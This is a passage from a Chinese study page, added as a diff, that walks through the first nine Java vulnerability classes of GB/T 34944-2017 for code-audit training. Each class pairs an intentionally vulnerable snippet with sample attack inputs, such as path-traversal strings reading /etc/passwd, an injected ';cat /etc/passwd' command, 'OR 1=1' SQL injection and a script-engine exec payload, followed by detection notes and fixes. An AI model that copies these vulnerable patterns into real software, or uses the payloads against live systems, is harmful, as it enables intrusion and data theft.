@@ -1,0 +1,1390 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-sp-mode="scroll">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GB/T 34944-2017 Java 源代码漏洞 44 类 · 实例源码解读</title>
+<style>
+:root {
+  --accent: #1557b0; --accent2: #0b3f8f; --accent3: #e8f0fb;
+  --bg: #f6f8fa; --panel: #ffffff; --text: rgba(0,0,0,0.94);
+  --muted: rgba(0,0,0,0.56); --faint: rgba(0,0,0,0.38);
+  --surface: #ffffff; --surface-soft: #f2f5f9; --code-bg: #f7f9fc;
+  --border: rgba(15,35,70,0.10); --border-strong: rgba(15,35,70,0.20);
+  --radius-sm: 6px; --radius: 10px; --radius-lg: 16px; --radius-full: 999px;
+  --shadow-1: 0 2px 8px rgba(15,35,70,.05);
+  --shadow-2: rgba(0,0,0,.04) 0 4px 18px, rgba(0,0,0,.027) 0 2px 8px, rgba(0,0,0,.02) 0 1px 3px;
+  --shadow-3: rgba(21,87,176,.18) 0 24px 48px -28px, rgba(0,0,0,.10) 0 12px 28px -16px;
+  --heading-font: "Plus Jakarta Sans", "Noto Serif SC", "PingFang SC", serif;
+  --serif-font: "Noto Serif SC", "Songti SC", serif;
+}
+* { box-sizing: border-box; }
+body {
+  margin: 0; background: var(--bg); color: var(--text);
+  font-family: -apple-system, "PingFang SC", "Microsoft YaHei", "Segoe UI", sans-serif;
+  font-size: 15px; line-height: 1.75; -webkit-font-smoothing: antialiased;
+}
+a { color: var(--accent); }
+.wrap { max-width: 1160px; margin: 0 auto; padding: 0 24px 96px; }
+
+/* DocHero — asymmetric split, left-aligned */
+.hero { padding: 72px 0 40px; }
+.hero-grid { display: grid; grid-template-columns: minmax(0,1.55fr) minmax(280px,.85fr); gap: 48px; align-items: center; }
+.eyebrow { display: inline-flex; align-items: center; gap: 8px; color: var(--accent); font-size: 12px; font-weight: 700; letter-spacing: .14em; text-transform: uppercase; }
+.eyebrow::before { content: ""; width: 24px; height: 2px; background: var(--accent); }
+.hero h1 { font-family: var(--serif-font); font-size: clamp(30px, 4.6vw, 54px); line-height: 1.18; letter-spacing: -.03em; margin: 16px 0 20px; font-weight: 700; }
+.hero h1 em { font-style: normal; color: var(--accent); }
+.hero-lead { max-width: 660px; color: var(--muted); font-size: 16px; margin: 0; }
+.hero-visual { background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius-lg); padding: 28px; box-shadow: var(--shadow-3); position: relative; overflow: hidden; }
+.hero-visual::after { content: ""; position: absolute; inset: 0 0 auto 0; height: 3px; background: linear-gradient(115deg, var(--accent), #4a86d8 55%, transparent); }
+.hero-visual .big { font-family: var(--heading-font); font-size: clamp(48px, 7vw, 76px); font-weight: 700; line-height: 1; letter-spacing: -.05em; color: var(--accent); font-variant-numeric: tabular-nums; }
+.hero-visual .big span { font-size: 20px; letter-spacing: 0; margin-left: 8px; color: var(--muted); }
+.flow { display: flex; align-items: center; gap: 8px; margin-top: 20px; font-family: var(--heading-font); font-weight: 700; font-size: 14px; }
+.flow b { background: var(--accent3); color: var(--accent2); border-radius: var(--radius-sm); padding: 6px 10px; font-weight: 700; }
+.flow i { font-style: normal; color: var(--faint); }
+.flow b:last-child { background: #fdecec; color: #a52727; }
+.hero-visual p { color: var(--muted); font-size: 12px; margin: 16px 0 0; }
+
+/* DataHighlight */
+.stats { display: grid; grid-template-columns: repeat(3, minmax(0,1fr)); gap: 16px; margin: 24px 0 48px; }
+.stat { background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius); padding: 20px 24px; box-shadow: var(--shadow-1); }
+.stat-num { font-family: var(--heading-font); font-size: 32px; font-weight: 700; color: var(--accent); line-height: 1.1; font-variant-numeric: tabular-nums; }
+.stat-label { color: var(--muted); font-size: 13px; margin-top: 6px; }
+
+/* QuoteBlock — source notes */
+.notes { display: grid; gap: 12px; margin-bottom: 48px; }
+.note { display: grid; grid-template-columns: 36px 1fr; gap: 16px; align-items: start; background: var(--surface); border-left: 3px solid var(--accent); border-radius: 0 var(--radius) var(--radius) 0; padding: 16px 20px; box-shadow: var(--shadow-1); }
+.note-mark { font-family: var(--heading-font); font-size: 12px; font-weight: 700; color: var(--accent); padding-top: 4px; }
+.note p { margin: 0; color: var(--muted); font-size: 14px; }
+
+/* Toolbar */
+.toolbar { position: sticky; top: 0; z-index: 20; display: flex; flex-wrap: wrap; align-items: center; gap: 12px; padding: 12px 0; margin-bottom: 16px; background: linear-gradient(180deg, var(--bg) 72%, rgba(246,248,250,0)); }
+.search { flex: 1 1 220px; min-width: 180px; position: relative; }
+.search input { width: 100%; min-height: 44px; border: 1px solid var(--border-strong); border-radius: var(--radius-full); background: var(--surface); padding: 0 18px 0 42px; color: var(--text); font-size: 14px; outline: none; transition: border-color .2s, box-shadow .2s; }
+.search input:focus { border-color: var(--accent); box-shadow: 0 0 0 3px rgba(21,87,176,.12); }
+.search::before { content: "⌕"; position: absolute; left: 16px; top: 50%; transform: translateY(-52%); color: var(--faint); font-size: 20px; }
+.chips { display: flex; flex-wrap: wrap; gap: 6px; }
+.chip { min-height: 36px; padding: 0 12px; border: 1px solid var(--border); border-radius: var(--radius-full); background: var(--surface); color: var(--muted); font-size: 12px; cursor: pointer; transition: transform .15s, box-shadow .2s, border-color .2s; }
+.chip span { opacity: .55; margin-left: 4px; font-variant-numeric: tabular-nums; }
+.chip:hover, .chip:active { transform: translateY(-1px); border-color: var(--accent); box-shadow: var(--shadow-1); }
+.chip.is-active { background: var(--accent); border-color: var(--accent); color: #fff; }
+.result-count { color: var(--faint); font-size: 12px; white-space: nowrap; font-variant-numeric: tabular-nums; }
+
+/* Two-column editorial layout: sticky index + content */
+.layout { display: grid; grid-template-columns: 200px minmax(0,1fr); gap: 32px; align-items: start; }
+.sidebar { position: sticky; top: 84px; display: grid; gap: 4px; }
+.side-title { font-size: 11px; letter-spacing: .12em; color: var(--faint); text-transform: uppercase; margin: 0 0 8px 10px; font-weight: 700; }
+.side-item { display: flex; align-items: center; gap: 8px; width: 100%; min-height: 40px; text-align: left; border: 0; background: transparent; color: var(--muted); border-radius: var(--radius-sm); padding: 0 10px; font-size: 13px; cursor: pointer; transition: background .2s, color .2s; }
+.side-item:hover, .side-item.is-active { background: var(--accent3); color: var(--accent2); }
+.side-dot { width: 6px; height: 6px; border-radius: 50%; background: var(--accent); opacity: .35; }
+.side-item.is-active .side-dot { opacity: 1; }
+.side-count { margin-left: auto; font-size: 11px; opacity: .6; font-variant-numeric: tabular-nums; }
+
+/* Vuln cards */
+.cards { display: grid; gap: 16px; }
+.vuln-card { background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius-lg); overflow: hidden; box-shadow: var(--shadow-2); transition: opacity .5s ease, transform .5s ease, box-shadow .25s ease, border-color .25s ease; }
+.vuln-card:hover { border-color: rgba(21,87,176,.30); box-shadow: var(--shadow-3); }
+.vuln-card.hidden { display: none; }
+.card-head { width: 100%; display: grid; grid-template-columns: 48px minmax(0,1fr) auto 24px; gap: 16px; align-items: center; min-height: 72px; padding: 12px 20px; border: 0; background: transparent; text-align: left; cursor: pointer; color: inherit; }
+.card-head:hover { background: linear-gradient(90deg, rgba(21,87,176,.05), transparent); }
+.card-num { font-family: var(--heading-font); font-size: 24px; font-weight: 700; color: var(--accent); font-variant-numeric: tabular-nums; letter-spacing: -.03em; }
+.card-title-wrap { display: grid; gap: 2px; min-width: 0; }
+.card-title { font-family: var(--serif-font); font-size: 17px; font-weight: 700; line-height: 1.35; }
+.card-meta { font-size: 12px; color: var(--faint); }
+.card-cat { font-size: 11px; padding: 5px 10px; border-radius: var(--radius-full); background: var(--accent3); color: var(--accent2); white-space: nowrap; }
+.card-toggle { color: var(--faint); font-size: 20px; line-height: 1; text-align: center; }
+.card-body { padding: 0 20px 22px; border-top: 1px dashed var(--border); }
+.vuln-card.collapsed .card-body { display: none; }
+.vuln-card.collapsed .card-toggle { transform: rotate(90deg); }
+.code-label { font-size: 11px; letter-spacing: .1em; color: var(--faint); text-transform: uppercase; margin: 18px 0 8px; font-weight: 700; }
+.code-block { margin: 0; background: var(--code-bg); border: 1px solid var(--border); border-radius: var(--radius); padding: 14px 16px; overflow-x: auto; font-size: 12.5px; line-height: 1.6; }
+.code-block code { font-family: ui-monospace, SFMono-Regular, Consolas, "Liberation Mono", monospace; color: #213044; display: block; min-width: max-content; }
+.code-line { display: block; white-space: pre; }
+.code-line::before { content: attr(data-line); display: inline-block; width: 2.2em; margin-right: 12px; text-align: right; color: #a7b4c6; user-select: none; }
+.facts { margin-top: 18px; display: grid; gap: 0; }
+.fact { display: grid; grid-template-columns: 132px minmax(0,1fr); gap: 16px; padding: 10px 0; border-top: 1px solid var(--border); }
+.fact:first-child { border-top: 0; }
+.fact-label { font-size: 12px; font-weight: 700; color: var(--accent2); }
+.fact-body { font-size: 13.5px; color: rgba(0,0,0,.82); }
+.fact-body strong { color: var(--text); }
+
+.empty { display: none; text-align: center; color: var(--faint); padding: 64px 16px; border: 1px dashed var(--border-strong); border-radius: var(--radius-lg); }
+
+footer { margin-top: 64px; padding-top: 24px; border-top: 1px solid var(--border); color: var(--faint); font-size: 12px; display: flex; justify-content: space-between; gap: 16px; flex-wrap: wrap; }
+.to-top { position: fixed; right: 24px; bottom: 24px; width: 44px; height: 44px; border-radius: 50%; border: 1px solid var(--border); background: var(--surface); color: var(--accent); box-shadow: var(--shadow-2); cursor: pointer; opacity: 0; pointer-events: none; transition: opacity .25s, transform .15s; }
+.to-top.show { opacity: 1; pointer-events: auto; }
+.to-top:hover { transform: translateY(-2px); }
+.to-top:active { transform: scale(.94); }
+
+.reveal { opacity: 0; transform: translateY(18px); }
+.reveal.in { opacity: 1; transform: none; }
+@media (max-width: 900px) {
+  .hero-grid { grid-template-columns: 1fr; gap: 32px; }
+  .layout { grid-template-columns: 1fr; }
+  .sidebar { position: static; grid-template-columns: repeat(2, minmax(0,1fr)); }
+  .side-title { grid-column: 1 / -1; }
+}
+@media (max-width: 640px) {
+  .wrap { padding: 0 16px 64px; }
+  .hero { padding-top: 48px; }
+  .stats { grid-template-columns: 1fr; gap: 8px; }
+  .stat { padding: 14px 18px; }
+  .toolbar { position: static; }
+  .card-head { grid-template-columns: 36px minmax(0,1fr) 20px; gap: 10px; padding: 12px 14px; }
+  .card-num { font-size: 18px; }
+  .card-cat { display: none; }
+  .card-body { padding: 0 14px 18px; }
+  .fact { grid-template-columns: 1fr; gap: 2px; }
+  .sidebar { grid-template-columns: 1fr 1fr; }
+  .hero-visual .big { font-size: clamp(40px, 10vw, 60px); }
+}
+@media (prefers-reduced-motion: reduce) {
+  html { scroll-behavior: auto; }
+  .reveal { opacity: 1; transform: none; }
+  * { animation-duration: .01ms !important; transition-duration: .01ms !important; }
+}
+
+
+
+
+
+
+<!-- SITE-NAV-CSS:START -->
+/* Unified site navigation */
+.site-nav{position:sticky;top:0;z-index:60;background:#fff;border-bottom:1px solid rgba(11,70,75,.12)}
+.site-nav-inner{max-width:1160px;min-height:66px;margin:0 auto;padding:0 24px;display:flex;align-items:center;gap:26px}
+.site-brand{display:flex;align-items:center;gap:10px;text-decoration:none!important;color:#123c40!important;font-weight:800;white-space:nowrap;letter-spacing:-.02em;font-size:15px}
+.site-brand-mark{width:30px;height:30px;display:grid;place-items:center;border-radius:9px;background:#0f6f77;color:#fff!important;font-family:ui-monospace,monospace;font-size:13px;box-shadow:0 5px 14px rgba(15,111,119,.2)}
+.site-brand small{display:block;font-size:9px;line-height:1.1;color:#779093;letter-spacing:.12em;font-weight:700;margin-top:2px}
+.site-links{display:flex;align-items:center;gap:4px;margin-left:auto}
+.site-links a{display:flex;align-items:center;gap:7px;min-height:38px;padding:0 13px;border-radius:9px;text-decoration:none!important;color:#52676a!important;font-size:13px;font-weight:650;white-space:nowrap;transition:background .16s,color .16s}
+.site-links a:hover{background:#edf6f6;color:#0a545b!important}
+.site-links a[aria-current="page"]{background:#0f6f77;color:#fff!important}
+.site-links a[aria-current="page"] .nav-icon{color:rgba(255,255,255,.85)}
+.site-links .nav-icon{font-size:14px;line-height:1}
+@media(max-width:760px){.site-nav-inner{padding:10px 16px 0;gap:8px;flex-wrap:wrap;min-height:0}.site-brand{font-size:14px}.site-links{width:100%;margin:0;overflow-x:auto;padding-bottom:9px;scrollbar-width:none}.site-links::-webkit-scrollbar{display:none}.site-links a{padding:0 11px;font-size:12px;min-height:35px}.site-links .nav-icon{display:none}}
+<!-- SITE-NAV-CSS:END -->
+</style>
+</head>
+<body>
+<!-- SITE-NAV:START -->
+<nav class="site-nav" aria-label="全站导航">
+  <div class="site-nav-inner">
+    <a class="site-brand" href="index.html" aria-label="GB/T 34944 学习站首页">
+      <span class="site-brand-mark" aria-hidden="true">&lt;/&gt;</span>
+      <span>GB/T 34944 学习站<small>CODE SECURITY LEARNING</small></span>
+    </a>
+    <div class="site-links"><a href="index.html"><span class="nav-icon" aria-hidden="true">⌂</span>首页</a><a href="standard.html" aria-current="page"><span class="nav-icon" aria-hidden="true">§</span>标准精读</a><a href="quiz.html"><span class="nav-icon" aria-hidden="true">✓</span>判类题库</a></div>
+  </div>
+</nav>
+<!-- SITE-NAV:END -->
+
+
+
+
+
+
+<div class="wrap">
+<header class="hero">
+  <div class="hero-grid">
+    <div>
+      <span class="eyebrow">Java 源码安全审计 · 速查手册</span>
+      <h1>GB/T 34944-2017<br><em>Java 源代码漏洞 44 类</em><br>实例源码解读</h1>
+      <p class="hero-lead">按“类”梳理标准条款，每类配一段可落地的实例源码，串起 source → sink 数据流、危害场景、判定要点、误报边界与修复示例。</p>
+    </div>
+    <aside class="hero-visual">
+      <div class="big stat-num" data-count="44">0<span>类漏洞</span></div>
+      <div class="flow"><b>source</b><i>→</i><b>sink</b></div>
+      <p>同一段代码可能命中多类；报告按类分别列出。</p>
+    </aside>
+  </div>
+</header>
+
+<section class="stats" aria-label="文档概览">
+  <div class="stat"><div class="stat-num" data-count="44">0</div><div class="stat-label">漏洞类别 · 逐类实例解读</div></div>
+  <div class="stat"><div class="stat-num" data-count="9">0</div><div class="stat-label">问题域 · 按标准条款归类</div></div>
+  <div class="stat"><div class="stat-num" data-count="6">0</div><div class="stat-label">分析维度 · 源码 / 数据流 / 危害 / 判定 / 边界 / 修复</div></div>
+</section>
+
+<section class="notes" aria-label="阅读说明"><div class="note"><span class="note-mark">01</span><p>每类给出：可对应真实场景的 Java 实例源码 → 数据流(source→sink) → 危害 → 判定要点 → 误报边界 → 修复示例。</p></div>
+<div class="note"><span class="note-mark">02</span><p>编号来源：苏州华克斯解析图表；6.2.4.1 / 6.2.5.1 / 6.2.5.2 三类编号依 CN-SEC 解读补全。</p></div>
+<div class="note"><span class="note-mark">03</span><p>提示：考试按“类”计分，同一段代码可能同时命中多类（如明文存口令 + SQL 注入），报告要分别列出。</p></div></section>
+
+<div class="toolbar">
+  <label class="search"><input id="search" type="search" placeholder="搜索漏洞名称、编号、代码片段或判定要点…" autocomplete="off" aria-label="搜索漏洞"></label>
+  <div class="chips" id="chips"><button class="chip is-active" type="button" data-cat="all">全部 <span>44</span></button><button class="chip" type="button" data-cat="行为问题">行为问题 <span>1</span></button><button class="chip" type="button" data-cat="路径错误">路径错误 <span>1</span></button><button class="chip" type="button" data-cat="数据处理">数据处理 <span>12</span></button><button class="chip" type="button" data-cat="安全功能">安全功能 <span>19</span></button><button class="chip" type="button" data-cat="处理程序错误">处理程序错误 <span>1</span></button><button class="chip" type="button" data-cat="不充分的封装">不充分的封装 <span>2</span></button><button class="chip" type="button" data-cat="时间和状态">时间和状态 <span>2</span></button><button class="chip" type="button" data-cat="Web问题">Web问题 <span>5</span></button><button class="chip" type="button" data-cat="用户界面错误">用户界面错误 <span>1</span></button></div>
+  <span class="result-count" id="resultCount">显示 44 / 44</span>
+</div>
+
+<div class="layout">
+  <nav class="sidebar" aria-label="问题域导航">
+    <p class="side-title">问题域导航</p>
+    <button class="side-item" type="button" data-cat="行为问题"><span class="side-dot"></span>行为问题<span class="side-count">1</span></button>
+<button class="side-item" type="button" data-cat="路径错误"><span class="side-dot"></span>路径错误<span class="side-count">1</span></button>
+<button class="side-item" type="button" data-cat="数据处理"><span class="side-dot"></span>数据处理<span class="side-count">12</span></button>
+<button class="side-item" type="button" data-cat="安全功能"><span class="side-dot"></span>安全功能<span class="side-count">19</span></button>
+<button class="side-item" type="button" data-cat="处理程序错误"><span class="side-dot"></span>处理程序错误<span class="side-count">1</span></button>
+<button class="side-item" type="button" data-cat="不充分的封装"><span class="side-dot"></span>不充分的封装<span class="side-count">2</span></button>
+<button class="side-item" type="button" data-cat="时间和状态"><span class="side-dot"></span>时间和状态<span class="side-count">2</span></button>
+<button class="side-item" type="button" data-cat="Web问题"><span class="side-dot"></span>Web问题<span class="side-count">5</span></button>
+<button class="side-item" type="button" data-cat="用户界面错误"><span class="side-dot"></span>用户界面错误<span class="side-count">1</span></button>
+  </nav>
+  <div>
+    <div class="cards" id="cards">
+<article class="vuln-card reveal" data-category="行为问题">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">01</span>
+    <span class="card-title-wrap">
+      <span class="card-title">不可控的内存分配</span>
+      <span class="card-meta">6.2.1.1 · 行为问题</span>
+    </span>
+    <span class="card-cat">行为问题</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/alloc&quot;)
+public String alloc(@RequestParam String size) {
+    int n = Integer.parseInt(size);              // source: 用户可控
+    byte[] buffer = new byte[n];                 // sink: 按 n 直接分配
+    return &quot;allocated &quot; + buffer.length;
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">size(request) → parseInt → new byte\[n\]（分配大小完全由外部输入决定）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">构造 size=2147483647 触发 OOM，服务进程崩溃或拒绝服务。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">数组、集合、缓冲区、字符串重复等内存分配的“大小/次数”参数来自外部且无上限校验。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">分配大小来自配置常量，或先校验 n\&lt;=MAX 再分配，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">设定合理上限（如 1MB），超限直接拒绝；用流式处理替代一次性大分配。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="路径错误">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">02</span>
+    <span class="card-title-wrap">
+      <span class="card-title">不可信的搜索路径</span>
+      <span class="card-meta">6.2.2.1 · 路径错误</span>
+    </span>
+    <span class="card-cat">路径错误</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void loadPlugin(String libName) {
+    System.loadLibrary(libName);   // 未指定绝对路径，依赖 java.library.path 搜索
+    Runtime.getRuntime().exec(&quot;tool&quot;); // 同样依赖 PATH 搜索可执行文件
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">libName(request) → System.loadLibrary → OS 按搜索路径逐个目录查找</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者在搜索路径中优先级更高的目录放同名恶意库/程序，导致执行攻击者代码。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">加载库、执行命令、打开关键资源时只给名称，依赖操作系统搜索路径定位。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用写死的绝对路径，或目录本身受控（普通用户不可写），则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">指定完整绝对路径；对搜索路径目录做权限控制；校验资源签名/哈希。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">03</span>
+    <span class="card-title-wrap">
+      <span class="card-title">相对路径遍历</span>
+      <span class="card-meta">6.2.3.1 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/download&quot;)
+public void download(@RequestParam String file, HttpServletResponse resp) throws IOException {
+    String path = &quot;../uploads/&quot; + file;                  // source: file
+    Files.copy(Paths.get(path), resp.getOutputStream());  // sink: 相对路径拼接后打开
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">file(request) → 字符串拼接 ../uploads/ → Paths.get → Files.copy</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">file=../../etc/passwd 可跳出上传目录读取系统任意文件。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">相对路径拼接外部输入，用 .. 逃出预期目录做读写。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">路径经 toRealPath/normalize 规范化，并校验必须以白名单根目录开头，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">base.resolve(file).normalize() 后校验 startsWith(base)；或直接只取文件名。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">04</span>
+    <span class="card-title-wrap">
+      <span class="card-title">绝对路径遍历</span>
+      <span class="card-meta">6.2.3.2 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/read&quot;)
+public String read(@RequestParam String path) throws IOException {
+    return new String(Files.readAllBytes(Paths.get(path))); // 用户输入直接当绝对路径
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">path(request) → Paths.get → Files.readAllBytes（绝对路径未被限定）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">path=/etc/shadow 直接读取任意系统文件，造成敏感信息泄露。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用户输入直接作为绝对路径使用，未限定根目录。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">路径被限定在白名单根目录下，或只取最后一段文件名，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">与 6.2.3.1 相同：拼接后规范化 + startsWith 白名单根目录校验。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">05</span>
+    <span class="card-title-wrap">
+      <span class="card-title">命令注入</span>
+      <span class="card-meta">6.2.3.3 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/ping&quot;)
+public String ping(@RequestParam String host) throws IOException {
+    Process p = Runtime.getRuntime().exec(&quot;ping -c 1 &quot; + host);
+    return new String(p.getInputStream().readAllBytes());
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">host(request) → 字符串拼接进命令串 → Runtime.exec（sink）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">host=127.0.0.1;cat /etc/passwd 可执行任意系统命令。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">外部输入拼进 shell/exec 命令，未过滤 ; | \&amp; $() 等元字符。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用 exec(String\[\] cmdarray) 参数化形式，且参数经白名单校验，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">用 ProcessBuilder 传参数数组；对 host 做正则白名单（仅 IP/域名字符）。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">06</span>
+    <span class="card-title-wrap">
+      <span class="card-title">SQL注入</span>
+      <span class="card-meta">6.2.3.4 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public User get(String id) {
+    String sql = &quot;SELECT * FROM users WHERE id = &quot; + id;   // id 来自 request
+    return jdbcTemplate.queryForObject(sql, User.class);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">id(request) → 字符串拼接 → executeQuery/createStatement（sink）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">id=1 OR 1=1 绕过认证； UNION SELECT 拖库；可写文件、提权。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用字符串拼接构造 SQL，sink 为 Statement.executeQuery/execute 等。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用 PreparedStatement 参数化绑定，或输入是常量/枚举白名单，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">全部改为 PreparedStatement 占位符 ? 绑定参数。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">07</span>
+    <span class="card-title-wrap">
+      <span class="card-title">代码注入</span>
+      <span class="card-meta">6.2.3.5 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/calc&quot;)
+public Object calc(@RequestParam String expr) {
+    ScriptEngine engine = new ScriptEngineManager().getEngineByName(&quot;js&quot;);
+    return engine.eval(expr);          // 用户表达式被解释执行
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">expr(request) → ScriptEngine.eval（sink）/ 反射 Class.forName(input)</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">expr=Java.type(&#x27;java.lang.Runtime&#x27;).getRuntime().exec(&#x27;calc&#x27;) 可执行任意命令。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用户输入作为脚本、表达式、反射类名或动态编译源码被解释执行。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">输入来自可信配置，或只从固定白名单类名/表达式中选择，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">改用受限表达式引擎并设白名单；禁止把用户数据传给 eval/反射加载。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">08</span>
+    <span class="card-title-wrap">
+      <span class="card-title">进程控制</span>
+      <span class="card-meta">6.2.3.6 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void run(@RequestParam String cmd, @RequestParam String arg) {
+    ProcessBuilder pb = new ProcessBuilder(cmd, arg);  // cmd、arg 用户可控
+    pb.start();
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">cmd/arg(request) → ProcessBuilder(...) → start()（进程被外部控制）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者指定 cmd=/bin/sh、arg=-c ... 执行任意命令。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">外部输入控制启动的进程、可执行文件路径或命令行参数。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">可执行文件名写死、参数来自服务端枚举白名单，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">命令固定写死；参数只接受白名单值；最小权限运行进程。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">09</span>
+    <span class="card-title-wrap">
+      <span class="card-title">信息通过错误消息泄露</span>
+      <span class="card-meta">6.2.3.7 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/user&quot;)
+public User get(@RequestParam String id) {
+    try { return dao.get(id); }
+    catch (SQLException e) {
+        throw new RuntimeException(e.getMessage()); // 异常详情回显客户端
+    }
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">SQLException.getMessage() → RuntimeException → 响应体（把内部错误抛给用户）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">泄露数据库结构、内部路径、账号名，为后续攻击提供情报。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">异常详情、堆栈、SQL 语句、内部路径被回显到客户端。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">只回显通用提示，详情仅写服务端日志，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">捕获后返回统一错误码；日志中记录完整异常供排查。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
